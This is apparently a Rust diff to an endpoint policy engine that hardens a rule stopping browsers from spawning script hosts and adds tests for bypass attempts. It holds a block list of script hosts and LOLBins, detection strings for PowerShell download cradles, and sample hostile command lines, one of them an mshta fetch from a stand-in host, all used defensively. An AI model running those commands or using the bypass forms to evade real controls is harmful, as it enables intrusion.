@@ -193,6 +193,69 @@ fn crit(field: Field, op: Operator, vals: &[&str]) -> Match {
     Match::Criterion(Criterion::new(field, op, vals.iter().copied()))
 }
 
+fn argv_crit(index: i16, op: Operator, vals: &[&str]) -> Match {
+    let mut c = Criterion::new(Field::ProcessArgv, op, vals.iter().copied());
+    c.arg_index = Some(index);
+    Match::Criterion(c)
+}
+
+/// Exempts only genuine Chromium-style native messaging `cmd.exe /c` or
+/// `cmd.exe /d /c` host launches whose extension origin (`chrome-extension://…`)
+/// and native-messaging pipe (`\\.\pipe\chrome.nativeMessaging…`) appear at
+/// valid positional `argv` indices, with no shell chaining or nested script host.
+fn browser_native_messaging_exemption() -> Match {
+    const DISALLOWED_HOST_EXACT: &[&str] = &["cmd"];
+    const DISALLOWED_HOST_SUBSTRS: &[&str] = &[
+        "powershell",
+        "pwsh",
+        "powers~",
+        "pwsh~",
+        "cmd.exe",
+        "wscript",
+        "cscript",
+        "mshta",
+        "certutil",
+        "rundll32",
+        "regsvr32",
+    ];
+    const EXT_ORIGIN_RE: &[&str] = &[r"chrome-extension://[a-z0-9._-]+/?"];
+    const PIPE_PREFIX: &[&str] = &[r"\\.\pipe\chrome.nativeMessaging"];
+
+    let pipe_tail = |direct_idx: i16| {
+        Match::Any(vec![
+            argv_crit(direct_idx, Operator::StartsWith, PIPE_PREFIX),
+            argv_crit(-1, Operator::StartsWith, PIPE_PREFIX),
+        ])
+    };
+
+    let c_form = Match::All(vec![
+        argv_crit(1, Operator::Equals, &["/c"]),
+        argv_crit(2, Operator::NotEquals, DISALLOWED_HOST_EXACT),
+        argv_crit(2, Operator::NotContains, DISALLOWED_HOST_SUBSTRS),
+        argv_crit(3, Operator::Regex, EXT_ORIGIN_RE),
+        pipe_tail(4),
+    ]);
+
+    let dc_form = Match::All(vec![
+        argv_crit(1, Operator::Equals, &["/d"]),
+        argv_crit(2, Operator::Equals, &["/c"]),
+        argv_crit(3, Operator::NotEquals, DISALLOWED_HOST_EXACT),
+        argv_crit(3, Operator::NotContains, DISALLOWED_HOST_SUBSTRS),
+        argv_crit(4, Operator::Regex, EXT_ORIGIN_RE),
+        pipe_tail(5),
+    ]);
+
+    Match::Not(Box::new(Match::All(vec![
+        crit(Field::PathFileName, Operator::Equals, &["cmd.exe"]),
+        crit(
+            Field::ProcessCommandLine,
+            Operator::NotContains,
+            &["&", "|"],
+        ),
+        Match::Any(vec![c_form, dc_form]),
+    ])))
+}
+
 impl ChildProcessRule {
     /// Compiles this [`ChildProcessRule`] into a validated policy [`Rule`].
     #[must_use]
@@ -368,11 +431,7 @@ pub fn builtin_child_process_templates() -> Vec<ChildProcessRule> {
             scope: LineageScope::Creator,
             applies_to_descendants: false,
             action: ChildProcessAction::Deny,
-            cmdline_condition: Some(crit(
-                Field::ProcessCommandLine,
-                Operator::NotContains,
-                &["chrome-extension://", r"\\.\pipe\chrome.nativeMessaging"],
-            )),
+            cmdline_condition: Some(browser_native_messaging_exemption()),
             message: "Web browsers are not permitted to spawn script hosts.".to_owned(),
             ism_refs: s(&["ISM-1491"]),
         },
@@ -411,6 +470,11 @@ pub fn builtin_child_process_templates() -> Vec<ChildProcessRule> {
             cmdline_condition: Some(Match::Any(vec![
                 crit(Field::ProcessParam, Operator::Equals, &["EncodedCommand"]),
                 crit(
+                    Field::ProcessArgv,
+                    Operator::Contains,
+                    &["http://", "https://", "--headless", "DownloadString", "iex"],
+                ),
+                crit(
                     Field::ProcessCommandLine,
                     Operator::Contains,
                     &["http://", "https://", "--headless", "DownloadString", "iex"],
@@ -430,11 +494,18 @@ pub fn builtin_child_process_templates() -> Vec<ChildProcessRule> {
             scope: LineageScope::Creator,
             applies_to_descendants: false,
             action: ChildProcessAction::Deny,
-            cmdline_condition: Some(crit(
-                Field::ProcessCommandLine,
-                Operator::Contains,
-                &[r"\Users\", r"\AppData\", r"\Temp\", r"\Downloads\"],
-            )),
+            cmdline_condition: Some(Match::Any(vec![
+                crit(
+                    Field::ProcessArgv,
+                    Operator::Contains,
+                    &[r"\Users\", r"\AppData\", r"\Temp\", r"\Downloads\"],
+                ),
+                crit(
+                    Field::ProcessCommandLine,
+                    Operator::Contains,
+                    &[r"\Users\", r"\AppData\", r"\Temp\", r"\Downloads\"],
+                ),
+            ])),
             message: "Shortcut-launched installer or HTA from a user-writable path is blocked.".to_owned(),
             ism_refs: s(&["ISM-1657", "ISM-1870"]),
         },
@@ -603,5 +674,104 @@ mod tests {
         );
         // Not matched by browser_to_script_hosts (falls through to unknown/default).
         assert!(d_nm.matched_rule().is_none());
+
+        // Chromium `/d /c` native-messaging form with `--parent-window` and pipes is also exempted.
+        let mut nm_dc_ctx = EvaluationContext::new();
+        nm_dc_ctx.process = ProcessContext {
+            creator: ProcessAncestor {
+                file_name: Some("msedge.exe".to_owned()),
+                ..ProcessAncestor::default()
+            },
+            ..ProcessContext::with_command_line(
+                r#"cmd.exe /d /c "C:\Program Files\Ext\host.cmd" chrome-extension://abcdefghijklmnop/ --parent-window=42 < \\.\pipe\chrome.nativeMessaging.in.1 > \\.\pipe\chrome.nativeMessaging.out.1"#,
+            )
+        };
+        let d_nm_dc = eval.evaluate(
+            &Subject {
+                object_type: ObjectType::Executable,
+                facts: &cmd_facts,
+                variables: &vars,
+                context: &nm_dc_ctx,
+            },
+            crate::decision::TraceId([0; 16]),
+        );
+        assert!(d_nm_dc.matched_rule().is_none());
+
+        // Attacker-injected `chrome-extension://` substrings MUST NOT bypass `browser_to_script_hosts`.
+        let bypass_attempts: &[(&str, &str)] = &[
+            (
+                r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+                r#"powershell.exe -c "echo chrome-extension://abcdef/ \\.\pipe\chrome.nativeMessaging.in.1""#,
+            ),
+            (
+                r"C:\Windows\System32\mshta.exe",
+                r#"mshta.exe http://evil.invalid/a.hta?q=chrome-extension://abcdef/"#,
+            ),
+            (
+                r"C:\Windows\System32\cmd.exe",
+                r#"cmd.exe /c calc.exe --note chrome-extension://abcdef/ \\.\pipe\chrome.nativeMessaging.in.1"#,
+            ),
+            (
+                r"C:\Windows\System32\cmd.exe",
+                r#"cmd.exe /c host.exe chrome-extension://abcdef/ \\.\pipe\chrome.nativeMessaging.in.1 & calc.exe"#,
+            ),
+            (
+                r"C:\Windows\System32\cmd.exe",
+                r#"cmd.exe /c powershell.exe chrome-extension://abcdef/ \\.\pipe\chrome.nativeMessaging.in.1"#,
+            ),
+            (
+                r"C:\Windows\System32\cmd.exe",
+                r#"cmd.exe /c host.exe chrome-extension://abcdef/"#,
+            ),
+        ];
+        for &(child_path, cmdline) in bypass_attempts {
+            let child_facts =
+                ObjectFacts::new().with_path(PathFact::new(child_path, &VolumeMap::default()));
+            let mut bctx = EvaluationContext::new();
+            bctx.process = ProcessContext {
+                creator: ProcessAncestor {
+                    file_name: Some("chrome.exe".to_owned()),
+                    ..ProcessAncestor::default()
+                },
+                ..ProcessContext::with_command_line(cmdline)
+            };
+            let d_bypass = eval.evaluate(
+                &Subject {
+                    object_type: ObjectType::Executable,
+                    facts: &child_facts,
+                    variables: &vars,
+                    context: &bctx,
+                },
+                crate::decision::TraceId([0; 16]),
+            );
+            assert!(
+                d_bypass.outcome().stops(),
+                "bypass attempt must be blocked: `{cmdline}` -> {d_bypass:?}"
+            );
+        }
+
+        // Quote-split user-writable path in `lnk_msiexec_mshta_user_writable` is still denied.
+        let msi_facts = ObjectFacts::new().with_path(PathFact::new(
+            r"C:\Windows\System32\msiexec.exe",
+            &VolumeMap::default(),
+        ));
+        let mut lnk_ctx = EvaluationContext::new();
+        lnk_ctx.process = ProcessContext {
+            creator: ProcessAncestor {
+                file_name: Some("explorer.exe".to_owned()),
+                ..ProcessAncestor::default()
+            },
+            ..ProcessContext::with_command_line(r#"msiexec.exe /i "C:\Us""ers\alice\evil.msi""#)
+        };
+        let d_lnk = eval.evaluate(
+            &Subject {
+                object_type: ObjectType::Executable,
+                facts: &msi_facts,
+                variables: &vars,
+                context: &lnk_ctx,
+            },
+            crate::decision::TraceId([0; 16]),
+        );
+        assert!(d_lnk.outcome().stops());
     }
 }
